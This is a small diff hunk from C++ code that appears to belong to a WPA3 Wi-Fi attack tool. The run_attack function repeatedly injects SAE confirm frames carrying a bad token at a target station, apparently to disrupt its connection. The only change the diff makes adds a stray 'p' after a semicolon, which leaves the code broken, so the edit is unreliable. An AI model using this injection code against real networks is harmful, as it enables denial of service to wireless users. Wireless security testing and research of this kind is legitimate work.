@@ -29,7 +29,7 @@ void run_attack(RunStatus &rs) {
 			const auto bytes = sae_helper::make_sae_confirm(ap_mac, sta_mac).serialize();
 			for(int i = 0; i < burst_size; ++i)
 				sendto(fd, bytes.data(), bytes.size(), MSG_DONTWAIT,
-					reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+					reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));p
 			injections += burst_size;
 			log(LogLevel::DEBUG, "Injected bad-token confirm x{} -> {}", burst_size, sta_mac.to_string());
 			return nullopt;
